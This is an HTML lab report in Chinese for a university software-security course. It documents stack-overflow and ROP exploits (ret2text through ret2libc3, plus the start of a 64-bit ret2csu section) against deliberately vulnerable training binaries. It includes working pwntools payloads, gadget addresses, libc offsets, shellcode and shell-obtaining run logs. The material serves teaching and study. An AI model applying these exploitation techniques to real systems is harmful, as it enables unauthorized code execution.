@@ -1,0 +1,1121 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<title>实验二（2A）ROP 与栈溢出利用实验报告</title>
+<style>
+@page {
+  size: A4;
+  margin: 18mm 16mm 18mm 16mm;
+}
+html { -webkit-print-color-adjust: exact; }
+body {
+  font-family: "PingFang SC", "Hiragino Sans GB", "Microsoft YaHei", "Noto Sans CJK SC", sans-serif;
+  font-size: 10.5pt;
+  line-height: 1.75;
+  color: #1f2328;
+  max-width: 100%;
+  margin: 0;
+}
+h1 {
+  font-size: 22pt;
+  text-align: center;
+  margin: 48mm 0 8mm 0;
+  letter-spacing: 1px;
+}
+h2 {
+  font-size: 15pt;
+  border-bottom: 1.5px solid #d0d7de;
+  padding-bottom: 3px;
+  margin-top: 26px;
+  page-break-after: avoid;
+}
+h3 {
+  font-size: 12.5pt;
+  margin-top: 20px;
+  page-break-after: avoid;
+}
+h4 {
+  font-size: 11pt;
+  margin-top: 14px;
+  page-break-after: avoid;
+}
+p { margin: 7px 0; text-align: justify; }
+ul, ol { margin: 6px 0 6px 0; padding-left: 24px; }
+li { margin: 3px 0; }
+code {
+  font-family: "SF Mono", Menlo, Consolas, monospace;
+  font-size: 9pt;
+  background: #f2f4f7;
+  padding: 1px 4px;
+  border-radius: 3px;
+}
+pre {
+  background: #f6f8fa;
+  border: 1px solid #d8dee4;
+  border-radius: 5px;
+  padding: 10px 12px;
+  overflow-x: auto;
+  page-break-inside: avoid;
+  line-height: 1.35;
+}
+pre code {
+  background: none;
+  padding: 0;
+  font-size: 8.6pt;
+}
+table {
+  border-collapse: collapse;
+  width: 100%;
+  margin: 10px 0;
+  font-size: 9.3pt;
+  page-break-inside: avoid;
+}
+th, td {
+  border: 1px solid #c9d1d9;
+  padding: 5px 7px;
+  text-align: left;
+  vertical-align: top;
+}
+th { background: #eef2f6; font-weight: 600; }
+tr:nth-child(even) td { background: #fafbfc; }
+blockquote {
+  border-left: 4px solid #c9d1d9;
+  color: #57606a;
+  margin: 10px 0;
+  padding: 2px 14px;
+  background: #fafbfc;
+}
+hr { border: none; border-top: 1px solid #d8dee4; margin: 20px 0; }
+a { color: #0969da; text-decoration: none; word-break: break-all; }
+img { max-width: 100%; }
+.page-break { page-break-before: always; }
+</style>
+</head>
+<body>
+<h1>实验二（2A）ROP 与栈溢出利用实验报告</h1>
+<p><strong>课程</strong>：软件安全（SSS）<br>
+<strong>实验</strong>：Lab 2A — ROP 与栈溢出利用<br>
+<strong>姓名</strong>：刘爽　<strong>学号</strong>：202628013229057<br>
+<strong>日期</strong>：2026 年 12 月 4 日<br>
+<strong>Git 仓库</strong>：<a href="https://github.com/SusieLynn9/UCAS_SSSLab/tree/lab-2a-rop-stack-overflow-exploitation/experiment2A">SusieLynn9/UCAS_SSSLab</a>　<strong>分支</strong>：<code>lab-2a-rop-stack-overflow-exploitation</code></p>
+<hr>
+<h2>目录</h2>
+<ol>
+<li>实验概述</li>
+<li>背景知识</li>
+<li>基础案例：从 ret2text 到 ret2libc3</li>
+<li>附加题：64 位 ret2csu（HITCON level5）</li>
+<li>防护机制对照与绕过分析</li>
+<li>问题排查与工程细节</li>
+<li>总结</li>
+<li>参考文献<br>
+附录 A　目录结构<br>
+附录 B　复现方法<br>
+附录 C　地址与偏移速查表</li>
+</ol>
+<hr>
+<h2 class="page-break">1 实验概述</h2>
+<h3>1.1 实验目标</h3>
+<p>本实验围绕 32 位 Linux 栈溢出，完成从“跳到程序自带后门”到“泄漏 libc 后调用 system”的完整 ROP 进阶链条，并额外完成一个 64 位 ret2csu 案例：</p>
+<ul>
+<li>ret2text：返回程序 <code>.text</code> 段中已有的 <code>system("/bin/sh")</code> 调用序列；</li>
+<li>ret2shellcode：把 shellcode 写入可执行的数据区并跳转执行；</li>
+<li>ret2syscall：用 ROP gadget 拼出 <code>execve("/bin/sh", NULL, NULL)</code> 系统调用；</li>
+<li>ret2libc1：程序自带 <code>system@plt</code> 与 <code>/bin/sh</code>，手工构造 cdecl 栈帧；</li>
+<li>ret2libc2：程序没有 <code>/bin/sh</code>，先用 <code>gets</code> 写入 <code>buf2</code>，再 <code>system(buf2)</code>；</li>
+<li>ret2libc3：泄漏 GOT 中的 libc 地址，计算 libc 基址后两阶段 getshell；</li>
+<li>附加题 ret2csu：在 64 位、无 <code>pop rdx</code> 的程序中，利用 <code>__libc_csu_init</code> 的通用 gadget 调用 <code>write</code>/<code>read</code>/<code>execve</code>。</li>
+</ul>
+<p>所有案例均给出真实运行日志；所有地址、偏移均由 <code>readelf</code>/<code>objdump</code>/<code>gdb</code> 与 pwntools 交叉验证，而不是照抄博客。</p>
+<h3>1.2 实验环境</h3>
+<p>实验在两种环境中完成，二者互补：</p>
+<table>
+<thead>
+<tr>
+<th>用途</th>
+<th>环境</th>
+<th>内核 / libc</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>主要复现环境</td>
+<td>macOS + Docker Desktop，<code>linux/amd64</code> 容器</td>
+<td>Ubuntu 20.04，glibc 2.31</td>
+<td>Dockerfile 固定工具链；6 个非 shellcode 案例在此运行</td>
+</tr>
+<tr>
+<td>动态调试 / ret2shellcode</td>
+<td>原生 x86_64 Linux 云主机</td>
+<td>Linux 6.6，glibc 2.35</td>
+<td>gdb 可正常读写 32 位寄存器；支持 <code>READ_IMPLIES_EXEC</code></td>
+</tr>
+</tbody>
+</table>
+<p>工具版本：</p>
+<pre><code class="language-text">pwntools 4.15.1
+binutils 2.34（as / objdump / readelf / nm）
+gcc 9.4（容器，支持 -m32）；gcc 11.4（云主机）
+gdb 12.1（云主机）
+ROPgadget（随镜像安装）
+</code></pre>
+<p>Docker 镜像基于 <code>ubuntu:20.04</code>，安装 <code>gcc-multilib</code>、<code>libc6-i386</code>、<code>binutils</code>、<code>gdb</code>、<code>patchelf</code> 与 pwntools。所有题目二进制只读挂载到 <code>/pwn/binaries</code>。</p>
+<h3>1.3 实验方法</h3>
+<p>每个案例遵循同一套流程，保证结论可复现：</p>
+<ol>
+<li><code>checksec</code> 确认 RELRO / Canary / NX / PIE；</li>
+<li><code>objdump -d</code> 或 IDA 定位漏洞函数、缓冲区、调用点；</li>
+<li>用 gdb 在 <code>gets</code>/<code>read</code> 调用点读取 <code>ebp/esp</code>，动态测量“缓冲区到返回地址”的偏移；</li>
+<li>用 pwntools 构造 payload，先用 cyclic 确认 EIP 可控，再替换为目标地址/ROP 链；</li>
+<li>运行 exploit，执行 <code>echo PWNED; id; uname -m</code> 作为成功判据；</li>
+<li>对照保护机制解释“为什么这条链可行”，并记录失败尝试与修正过程。</li>
+</ol>
+<hr>
+<h2>2 背景知识</h2>
+<h3>2.1 i386 函数调用与栈帧</h3>
+<p>32 位 Linux 使用 cdecl 调用约定：参数从右向左压栈，返回值在 <code>eax</code>，调用者负责清理参数。进入函数后典型序言为：</p>
+<pre><code class="language-asm">push ebp
+mov  ebp, esp
+sub  esp, 0x...
+</code></pre>
+<p>此时 <code>[ebp]</code> 是调用者的 <code>ebp</code>，<code>[ebp+4]</code> 是返回地址。局部数组 <code>buf</code> 位于 <code>ebp</code> 之下。若 <code>gets(buf)</code> 不限制长度，就可以从 <code>buf</code> 一直写到 <code>[ebp+4]</code>，覆盖返回地址。</p>
+<p>关键点：<strong>用 <code>ret</code> 进入一个函数时，栈布局与 <code>call</code> 进入不同</strong>。<code>ret</code> 只弹出返回地址，不会压入新的返回地址；因此若直接返回到 <code>system@plt</code>，必须自己布置：</p>
+<pre><code class="language-text">[system@plt] [system 的返回地址] [system 的参数]
+</code></pre>
+<p>这就是 ret2libc1/2 中“假返回地址”存在的原因。</p>
+<h3>2.2 x86-64 System V ABI</h3>
+<p>64 位下前六个整型参数依次放在 <code>rdi, rsi, rdx, rcx, r8, r9</code>，返回值在 <code>rax</code>。因此 64 位 ROP 的核心是寻找：</p>
+<pre><code class="language-asm">pop rdi; ret
+pop rsi; ret
+pop rdx; ret
+</code></pre>
+<p>本题 level5 中没有 <code>pop rdx; ret</code>，这正是 ret2csu 要解决的问题。</p>
+<h3>2.3 PLT/GOT、ASLR 与 NX</h3>
+<ul>
+<li><strong>PLT/GOT</strong>：动态链接函数在程序中通过 <code>func@plt</code> 跳转到 GOT 表项；首次调用后 GOT 中保存真实 libc 地址。Partial RELRO 下 GOT 可读，<code>puts(puts@got)</code> 可以泄漏 libc。</li>
+<li><strong>ASLR</strong>：栈、libc、堆的基址随机化；但非 PIE 程序的代码段固定，PLT 地址固定。</li>
+<li><strong>NX</strong>：数据页不可执行。ret2shellcode 依赖“数据段可执行”的旧语义；NX 开启后必须转向 ROP 或 <code>mprotect</code>。</li>
+<li><strong>Canary</strong>：栈保护，覆盖返回地址前会检查 <code>fs:0x14</code> 处的金丝雀；本题所有二进制均未开启。</li>
+<li><strong>PIE</strong>：代码段随机化；本题基础题均未开启，level5 也未开启。</li>
+</ul>
+<h3>2.4 本次用到的 pwntools 能力</h3>
+<pre><code class="language-python">elf.plt[&quot;system&quot;]          # PLT 地址
+elf.got[&quot;puts&quot;]            # GOT 地址
+elf.symbols[&quot;buf2&quot;]        # 符号地址
+next(elf.search(b&quot;/bin/sh&quot;))
+flat(...)                  # 按小端打包并拼接
+asm(shellcraft.sh())       # 生成 shellcode
+u32(p.recv(4))             # 解析 32 位泄漏
+u64(p.recv(8))             # 解析 64 位泄漏
+</code></pre>
+<hr>
+<h2 class="page-break">3 基础案例：从 ret2text 到 ret2libc3</h2>
+<h3>3.1 ret2text：返回已有的 <code>system("/bin/sh")</code></h3>
+<h4>3.1.1 程序与保护</h4>
+<p><code>ret2text.c</code> 中 <code>secure()</code> 在猜中随机数时执行 <code>system("/bin/sh")</code>，但随机数不可预测。真正的“后门”不是逻辑，而是编译后的指令序列：</p>
+<pre><code class="language-c">void secure(void) {
+    int secretcode, input;
+    srand(time(NULL));
+    secretcode = rand();
+    scanf(&quot;%d&quot;, &amp;input);
+    if (input == secretcode)
+        system(&quot;/bin/sh&quot;);
+}
+</code></pre>
+<p>保护信息：</p>
+<pre><code class="language-text">RELRO: Partial RELRO    Canary: No    NX: Enabled
+PIE: No PIE (0x8048000)  Stripped: No
+</code></pre>
+<h4>3.1.2 关键反汇编</h4>
+<pre><code class="language-asm">0804863a:  mov dword ptr [esp], 0x8048763   ; &quot;/bin/sh&quot;
+08048641:  call 0x8048490 &lt;system@plt&gt;
+08048646:  leave
+08048647:  ret
+</code></pre>
+<p><code>0x0804863a</code> 是一条“自带参数”的调用序列：它先把 <code>/bin/sh</code> 放到 <code>[esp]</code>，再 <code>call system</code>。因此 payload 不需要再伪造 <code>system</code> 的返回地址和参数，只需要把返回地址改成 <code>0x0804863a</code>。</p>
+<h4>3.1.3 偏移测量</h4>
+<p>gdb 在 <code>call gets</code> 处测得：</p>
+<pre><code class="language-text">ebp=0xffff5108  esp=0xffff5080  buf=esp+0x1c  offset=112
+</code></pre>
+<p><code>buf</code> 距 <code>saved ebp</code> 为 <code>0x6c = 108</code> 字节（100 字节数组 + 8 字节编译器填充），再加 4 字节 saved ebp，返回地址偏移为 <code>0x6c + 4 = 0x70 = 112</code>。这与“100 + 4 = 104”的直觉不同，说明<strong>偏移必须动态测量，不能只看源码数组长度</strong>。</p>
+<h4>3.1.4 Payload</h4>
+<pre><code class="language-python">payload = b&quot;A&quot; * 112 + p32(0x0804863a)
+</code></pre>
+<table>
+<thead>
+<tr>
+<th>偏移</th>
+<th>内容</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>0x00–0x6f</td>
+<td><code>A</code> × 112</td>
+<td>覆盖 buf、填充与 saved ebp</td>
+</tr>
+<tr>
+<td>0x70</td>
+<td><code>0x0804863a</code></td>
+<td>返回地址，进入 <code>mov [esp], "/bin/sh"; call system</code></td>
+</tr>
+</tbody>
+</table>
+<p>运行结果：</p>
+<pre><code class="language-text">Maybe I will tell you next time !PWNED
+uid=0(root) gid=0(root) groups=0(root)
+x86_64
+[+] 验证标记 PWNED 已出现，exploit 成功
+</code></pre>
+<p>shell 退出后进程因 <code>leave</code> 使用了被覆盖的 <code>ebp</code> 而崩溃（SIGSEGV），但此时命令已经执行，不影响利用。这也是 ret2text 与 ret2libc 的典型现象。</p>
+<hr>
+<h3>3.2 ret2shellcode：把 shellcode 写进 buf2</h3>
+<h4>3.2.1 程序与保护</h4>
+<pre><code class="language-c">char buf2[100];
+
+int main(void) {
+    char buf[100];
+    printf(&quot;No system for you this time !!!\n&quot;);
+    gets(buf);
+    strncpy(buf2, buf, 100);
+    printf(&quot;bye bye ~&quot;);
+    return 0;
+}
+</code></pre>
+<p>保护：</p>
+<pre><code class="language-text">RELRO: Partial RELRO    Canary: No
+NX: NX enabled on new kernels
+PIE: No PIE (0x8048000)
+Stack: Executable       RWX: Has RWX segments
+</code></pre>
+<p><code>gets</code> 先把输入读入栈上的 <code>buf</code>，<code>strncpy</code> 再把前 100 字节复制到全局 <code>.bss</code> 的 <code>buf2</code>（<code>0x0804a080</code>）。返回地址覆盖为 <code>buf2</code> 后，程序就会在 <code>buf2</code> 上执行。</p>
+<h4>3.2.2 NX 语义与运行环境差异（重要）</h4>
+<p><code>checksec</code> 同时给出 “NX enabled on new kernels” 与 “Stack: Executable / RWX”，说明该二进制请求了可执行栈（<code>GNU_STACK=RWE</code>），但 <code>.bss</code> 本身位于 RW 段。它能在旧环境执行，依赖 32 位 Linux 的 <code>READ_IMPLIES_EXEC</code> 语义：当进程带有该 personality 标志时，所有可读映射都带执行权限。</p>
+<ul>
+<li>在原生 x86_64 Linux 上，<code>setarch -X ./ret2shellcode</code> 打开 <code>READ_IMPLIES_EXEC</code> 后，<code>buf2</code> 可执行，exploit 成功；</li>
+<li>在 Apple Silicon 的 Docker Desktop 中，32 位程序由 qemu 用户态模拟执行，qemu 不实现该 personality，<code>.bss</code> 始终是 <code>rw-p</code>，因此原版 exploit 在容器内会段错误。</li>
+</ul>
+<p>这不是 payload 写错，而是执行环境的内核语义差异。报告如实保留两种环境的结果，脚本提供 <code>--compat</code> 选项在原生 Linux 上复现旧语义。</p>
+<h4>3.2.3 Payload 与结果</h4>
+<pre><code class="language-python">shellcode = asm(shellcraft.sh())          # 44 字节
+payload = shellcode.ljust(112, b&quot;\x90&quot;) + p32(0x0804a080)
+</code></pre>
+<table>
+<thead>
+<tr>
+<th>偏移</th>
+<th>内容</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>0x00–0x2b</td>
+<td><code>shellcraft.sh()</code>（44 字节，<code>execve("/bin/sh", 0, 0)</code>）</td>
+</tr>
+<tr>
+<td>0x2c–0x6f</td>
+<td><code>NOP</code> 填充至 112 字节</td>
+</tr>
+<tr>
+<td>0x70</td>
+<td><code>p32(buf2)</code> = <code>0x0804a080</code></td>
+</tr>
+</tbody>
+</table>
+<p>原生环境运行结果：</p>
+<pre><code class="language-text">bye bye ~PWNED
+uid=1234(user) gid=1234(user) groups=1234(user)
+x86_64
+[+] 验证标记 PWNED 已出现，exploit 成功
+</code></pre>
+<hr>
+<h3>3.3 ret2syscall：用 gadget 拼出 execve</h3>
+<h4>3.3.1 程序与保护</h4>
+<p><code>ret2syscall.c</code> 只做 <code>gets(buf)</code>，没有 <code>system</code>，也没有可执行栈。但它静态链接，代码段中能找到大量 gadget；同时全局变量 <code>char *shell = "/bin/sh"</code> 把字符串留在了 <code>.rodata</code>：</p>
+<pre><code class="language-c">char *shell = &quot;/bin/sh&quot;;
+int main(void) {
+    char buf[100];
+    printf(&quot;This time, no system() and NO SHELLCODE!!!\n&quot;);
+    printf(&quot;What do you plan to do?\n&quot;);
+    gets(buf);
+    return 0;
+}
+</code></pre>
+<p>保护：</p>
+<pre><code class="language-text">RELRO: Partial RELRO    Canary: No    NX: Enabled
+PIE: No PIE (0x8048000)
+</code></pre>
+<h4>3.3.2 Gadget 表</h4>
+<table>
+<thead>
+<tr>
+<th>Gadget / 数据</th>
+<th>地址</th>
+<th>字节校验</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>pop eax; ret</code></td>
+<td><code>0x080bb196</code></td>
+<td><code>58 c3</code></td>
+</tr>
+<tr>
+<td><code>pop edx; pop ecx; pop ebx; ret</code></td>
+<td><code>0x0806eb90</code></td>
+<td><code>5a 59 5b c3</code></td>
+</tr>
+<tr>
+<td><code>int 0x80</code></td>
+<td><code>0x08049421</code></td>
+<td><code>cd 80</code></td>
+</tr>
+<tr>
+<td><code>"/bin/sh"</code></td>
+<td><code>0x080be408</code></td>
+<td><code>2f 62 69 6e 2f 73 68 00</code></td>
+</tr>
+</tbody>
+</table>
+<p>脚本在运行前用 <code>elf.read(addr, n)</code> 校验这些字节，避免地址抄错或二进制版本不一致。</p>
+<h4>3.3.3 系统调用约定</h4>
+<p>i386 的 <code>execve</code> 系统调用号为 11：</p>
+<pre><code class="language-text">eax = 11
+ebx = &amp;&quot;/bin/sh&quot;      # filename
+ecx = 0               # argv = NULL
+edx = 0               # envp = NULL
+int 0x80
+</code></pre>
+<h4>3.3.4 Payload</h4>
+<pre><code class="language-python">payload = flat(
+    b&quot;A&quot; * 112,
+    p32(0x080bb196), p32(11),
+    p32(0x0806eb90), p32(0), p32(0), p32(0x080be408),
+    p32(0x08049421),
+)
+</code></pre>
+<p>栈布局：</p>
+<pre><code class="language-text">[112 A]
+[pop eax; ret] [11]
+[pop edx; pop ecx; pop ebx; ret] [0] [0] [&amp;&quot;/bin/sh&quot;]
+[int 0x80]
+</code></pre>
+<p>运行结果：</p>
+<pre><code class="language-text">PWNED
+uid=0(root) gid=0(root) groups=0(root)
+x86_64
+[+] 验证标记 PWNED 已出现，exploit 成功
+</code></pre>
+<hr>
+<h3>3.4 ret2libc1：手工构造 system 的 cdecl 栈帧</h3>
+<h4>3.4.1 程序与保护</h4>
+<pre><code class="language-c">char *shell = &quot;/bin/sh&quot;;
+char buf2[100];
+
+int main(void) {
+    char buf1[100];
+    printf(&quot;RET2LIBC &gt;_&lt;\n&quot;);
+    gets(buf1);
+    return 0;
+}
+</code></pre>
+<p>程序没有调用 <code>system("/bin/sh")</code> 的逻辑（<code>secure</code> 里是 <code>system("shell!?")</code>），但全局 <code>shell</code> 让 <code>/bin/sh</code> 留在 <code>.rodata</code>；动态链接又提供了 <code>system@plt</code>。</p>
+<p>保护：Partial RELRO / No canary / NX / No PIE。</p>
+<h4>3.4.2 关键地址</h4>
+<table>
+<thead>
+<tr>
+<th>符号</th>
+<th>地址</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>system@plt</code></td>
+<td><code>0x08048460</code></td>
+</tr>
+<tr>
+<td><code>"/bin/sh"</code></td>
+<td><code>0x08048720</code></td>
+</tr>
+<tr>
+<td>返回地址偏移</td>
+<td><code>112</code></td>
+</tr>
+</tbody>
+</table>
+<h4>3.4.3 栈帧</h4>
+<p>用 <code>ret</code> 进入 <code>system</code> 时，<code>system</code> 认为 <code>[esp]</code> 是返回地址、<code>[esp+4]</code> 是第一个参数：</p>
+<pre><code class="language-text">[112 A] [system@plt] [fake_ret = 0xdeadbeef] [&amp;&quot;/bin/sh&quot;]
+</code></pre>
+<p><code>fake_ret</code> 只是为了让 <code>system</code> 的 <code>ret</code> 有东西可弹；shell 退出后进程会跳到 <code>0xdeadbeef</code> 崩溃，不影响命令执行。</p>
+<p>运行结果：</p>
+<pre><code class="language-text">PWNED
+uid=0(root) gid=0(root) groups=0(root)
+x86_64
+[+] 验证标记 PWNED 已出现，exploit 成功
+</code></pre>
+<hr>
+<h3>3.5 ret2libc2：先用 gets 写入 <code>/bin/sh</code>，再 system</h3>
+<h4>3.5.1 程序与保护</h4>
+<pre><code class="language-c">char buf2[100];
+int main(void) {
+    char buf1[100];
+    printf(&quot;Something surprise here, but I don't think it will work.\n&quot;);
+    printf(&quot;What do you think ?&quot;);
+    gets(buf1);
+    return 0;
+}
+</code></pre>
+<p>程序既没有 <code>/bin/sh</code> 字符串，也没有 <code>system("/bin/sh")</code> 逻辑，但有 <code>gets@plt</code>、<code>system@plt</code> 和可写的 <code>buf2</code>（<code>0x0804a080</code>）。思路是：</p>
+<ol>
+<li>第一段 ROP 调用 <code>gets(buf2)</code>，把 <code>/bin/sh</code> 写进 <code>buf2</code>；</li>
+<li><code>gets</code> 返回后调用 <code>system(buf2)</code>。</li>
+</ol>
+<p>保护：Partial RELRO / No canary / NX / No PIE。</p>
+<h4>3.5.2 方案 A：不加 gadget，直接拼接</h4>
+<pre><code class="language-text">偏移 0x00–0x6f : 112 A
+偏移 0x70      : gets@plt
+偏移 0x74      : system@plt     ← gets 的返回地址
+偏移 0x78      : buf2           ← gets 的参数
+偏移 0x7c      : buf2           ← system 的参数
+</code></pre>
+<p><code>gets</code> 返回时 <code>ret</code> 弹出 <code>system@plt</code>，<code>esp</code> 指向 <code>0x78</code>；此时 <code>system</code> 的返回地址是 <code>[esp] = buf2</code>，第一个参数是 <code>[esp+4] = buf2</code>。也就是说，<code>gets</code> 的参数槽同时充当了 <code>system</code> 的返回地址槽，最后再补一个 <code>buf2</code> 作为真正的参数。</p>
+<pre><code class="language-python">payload = flat(b&quot;A&quot;*112, p32(gets), p32(system), p32(buf2), p32(buf2))
+p.sendline(payload)
+p.sendline(b&quot;/bin/sh\x00&quot;)
+</code></pre>
+<h4>3.5.3 方案 B：用 <code>pop ebx; ret</code> 平衡栈</h4>
+<pre><code class="language-text">[112 A] [gets@plt] [pop_ebx] [buf2] [system@plt] [0xdeadbeef] [buf2]
+</code></pre>
+<p><code>gets</code> 返回后先 <code>pop ebx</code> 弹掉参数 <code>buf2</code>，再 <code>ret</code> 到 <code>system</code>；<code>system</code> 的返回地址为 <code>0xdeadbeef</code>，参数为 <code>buf2</code>。方案 B 更直观，但多依赖一个 gadget；方案 A 更短。两种方案均在 Docker 中验证成功。</p>
+<table>
+<thead>
+<tr>
+<th>方案</th>
+<th>payload 长度</th>
+<th>依赖</th>
+<th>结果</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>A</td>
+<td>128 字节</td>
+<td>无额外 gadget</td>
+<td>PWNED</td>
+</tr>
+<tr>
+<td>B</td>
+<td>136 字节</td>
+<td><code>pop ebx; ret</code> (<code>0x0804843d</code>)</td>
+<td>PWNED</td>
+</tr>
+</tbody>
+</table>
+<p>运行结果（方案 A）：</p>
+<pre><code class="language-text">PWNED
+uid=0(root) gid=0(root) groups=0(root)
+x86_64
+[+] 验证标记 PWNED 已出现，exploit 成功
+</code></pre>
+<hr>
+<h3>3.6 ret2libc3：泄漏 GOT，计算 libc 基址</h3>
+<h4>3.6.1 程序与保护</h4>
+<pre><code class="language-c">char buf2[100];
+int main(void) {
+    char buf1[100];
+    printf(&quot;No surprise anymore, system disappeard QQ.\n&quot;);
+    printf(&quot;Can you find it !?&quot;);
+    gets(buf1);
+    return 0;
+}
+</code></pre>
+<p>程序没有 <code>system</code>，也没有 <code>/bin/sh</code>；但导入了 <code>puts</code>，且 Partial RELRO 允许读 GOT。系统开启 ASLR，libc 基址每次运行不同。</p>
+<p>保护：Partial RELRO / No canary / NX / No PIE。</p>
+<h4>3.6.2 两阶段设计</h4>
+<p>阶段 1：调用 <code>puts(puts@got)</code> 打印 <code>puts</code> 的运行时地址，然后返回 <code>main</code> 再次触发 <code>gets</code>：</p>
+<pre><code class="language-python">payload1 = flat(b&quot;A&quot;*112, p32(puts_plt), p32(main), p32(puts_got))
+p.sendlineafter(b&quot;!?&quot;, payload1)
+puts_addr = u32(p.recv(4))
+libc_base = puts_addr - libc.symbols[&quot;puts&quot;]
+</code></pre>
+<p>阶段 2：用 libc 基址计算 <code>system</code> 与 <code>/bin/sh</code>，再次溢出：</p>
+<pre><code class="language-python">payload2 = flat(b&quot;A&quot;*104, p32(system), p32(0xdeadbeef), p32(binsh))
+p.sendlineafter(b&quot;!?&quot;, payload2)
+</code></pre>
+<h4>3.6.3 为什么第二次偏移是 104 而不是 112</h4>
+<p><code>main</code> 的序言包含：</p>
+<pre><code class="language-asm">and esp, 0xfffffff0
+add esp, 0xffffff80
+lea eax, [esp+0x1c]
+</code></pre>
+<p><code>and esp, -16</code> 会把栈指针对齐到 16 字节，因此 <code>buf</code> 相对 <code>ebp</code> 的距离取决于进入 <code>main</code> 时 <code>esp</code> 的低 4 位。第一次由 <code>__libc_start_main</code> 调用 <code>main</code> 时，<code>ebp - buf = 0x6c</code>，偏移 112；第二次通过 <code>ret</code> 返回 <code>main</code> 时，栈位置变化，<code>ebp - buf = 0x64</code>，偏移 104。gdb 实测：</p>
+<pre><code class="language-text">1st ebp=0xffff5108 esp=0xffff5080 offset=112
+2nd ebp=0xffff5110 esp=0xffff5090 offset=104
+</code></pre>
+<p>这也是为什么“第一次能打通、第二次打不通”时，应该先怀疑栈对齐而不是 libc 偏移。</p>
+<h4>3.6.4 libc 偏移（Ubuntu 20.04 / glibc 2.31）</h4>
+<table>
+<thead>
+<tr>
+<th>符号</th>
+<th>offset</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>puts</code></td>
+<td><code>0x0006d1e0</code></td>
+</tr>
+<tr>
+<td><code>system</code></td>
+<td><code>0x00041360</code></td>
+</tr>
+<tr>
+<td><code>"/bin/sh"</code></td>
+<td><code>0x0018c363</code></td>
+</tr>
+</tbody>
+</table>
+<p>运行日志（Docker）：</p>
+<pre><code class="language-text">泄漏 puts = 0x408a51e0
+libc_base = 0x40838000 (页对齐: True)
+system    = 0x40879360
+/bin/sh   = 0x409c4363
+阶段 2 偏移 = 104
+PWNED
+uid=0(root) gid=0(root) groups=0(root)
+</code></pre>
+<p><code>libc_base &amp; 0xfff == 0</code> 是泄漏正确的重要判据；脚本把它写成 <code>check()</code>，避免在错误基址上继续构造。</p>
+<hr>
+<h2 class="page-break">4 附加题：64 位 ret2csu（HITCON level5）</h2>
+<blockquote>
+<p>题目来源：CTF-Wiki “中级 ROP” 示例，HITCON Training level5。<br>
+该节为附加题主体，包含题目分析、gadget 原理、三阶段利用、完整 payload 与运行结果。</p>
+</blockquote>
+<h3>4.1 题目与保护</h3>
+<p><code>level5.c</code>：</p>
+<pre><code class="language-c">#undef _FORTIFY_SOURCE
+#include &lt;stdio.h&gt;
+#include &lt;stdlib.h&gt;
+#include &lt;unistd.h&gt;
+
+void vulnerable_function() {
+    char buf[128];
+    read(STDIN_FILENO, buf, 512);
+}
+
+int main(int argc, char** argv) {
+    write(STDOUT_FILENO, &quot;Hello, World\n&quot;, 13);
+    vulnerable_function();
+}
+</code></pre>
+<p><code>read</code> 允许写入 512 字节，而 <code>buf</code> 只有 128 字节，典型的栈溢出。</p>
+<p>保护：</p>
+<pre><code class="language-text">RELRO: Partial RELRO    Canary: No    NX: Enabled
+PIE: No PIE (0x400000)  Stripped: No
+</code></pre>
+<p>关键地址：</p>
+<table>
+<thead>
+<tr>
+<th>符号</th>
+<th>地址</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>vulnerable_function</code></td>
+<td><code>0x400566</code></td>
+</tr>
+<tr>
+<td><code>main</code></td>
+<td><code>0x400587</code></td>
+</tr>
+<tr>
+<td><code>write@got</code></td>
+<td><code>0x601018</code></td>
+</tr>
+<tr>
+<td><code>read@got</code></td>
+<td><code>0x601020</code></td>
+</tr>
+<tr>
+<td><code>.bss</code></td>
+<td><code>0x601040</code></td>
+</tr>
+<tr>
+<td><code>csu_end</code> (<code>pop rbx; ...; ret</code>)</td>
+<td><code>0x40061a</code></td>
+</tr>
+<tr>
+<td><code>csu_front</code> (<code>mov rdx, r13; ...; call</code>)</td>
+<td><code>0x400600</code></td>
+</tr>
+</tbody>
+</table>
+<p>偏移：<code>buf[128] + saved rbp[8] = 136</code>，gdb 实测 <code>rbp+8 - (rbp-0x80) = 136</code>。</p>
+<h3>4.2 为什么需要 ret2csu</h3>
+<p>64 位函数调用依赖寄存器传参。要调用 <code>write(1, write_got, 8)</code>，需要：</p>
+<pre><code class="language-text">rdi = 1
+rsi = write_got
+rdx = 8
+</code></pre>
+<p>但 level5 的代码里没有 <code>pop rdi; ret</code>、<code>pop rsi; ret</code>、<code>pop rdx; ret</code> 这样的完整 gadget。<code>__libc_csu_init</code> 是 GCC 为静态初始化数组生成的通用函数，编译器会给它生成一段“批量传参 + 间接调用”的代码，正好可以被拆成两段 gadget：</p>
+<pre><code class="language-asm">400600 &lt;+0x40&gt;:
+  mov  rdx, r13
+  mov  rsi, r14
+  mov  edi, r15d
+  call QWORD PTR [r12+rbx*8]
+  add  rbx, 0x1
+  cmp  rbx, rbp
+  jne  400600
+400616:
+  add  rsp, 0x8
+40061a:
+  pop  rbx
+  pop  rbp
+  pop  r12
+  pop  r13
+  pop  r14
+  pop  r15
+  ret
+</code></pre>
+<p><code>csu_end</code>（<code>0x40061a</code>）负责从栈上弹出 6 个值到 <code>rbx/rbp/r12/r13/r14/r15</code>，然后 <code>ret</code> 到 <code>csu_front</code>（<code>0x400600</code>）。<code>csu_front</code> 把 <code>r13/r14/r15d</code> 分别送进 <code>rdx/rsi/edi</code>，再执行 <code>call [r12 + rbx*8]</code>。</p>
+<h3>4.3 gadget 的约束与 0x38 填充</h3>
+<p><code>csu_front</code> 在 <code>call</code> 之后还有一段收尾逻辑：</p>
+<ol>
+<li><code>add rbx, 1</code>；</li>
+<li><code>cmp rbx, rbp</code>；</li>
+<li>若不等则跳回 <code>400600</code>，形成循环；</li>
+<li>若相等则 <code>add rsp, 8</code>，再弹 6 个寄存器，最后 <code>ret</code>。</li>
+</ol>
+<p>为了让 <code>call</code> 只执行一次并顺利返回，取：</p>
+<pre><code class="language-text">rbx = 0
+rbp = 1
+</code></pre>
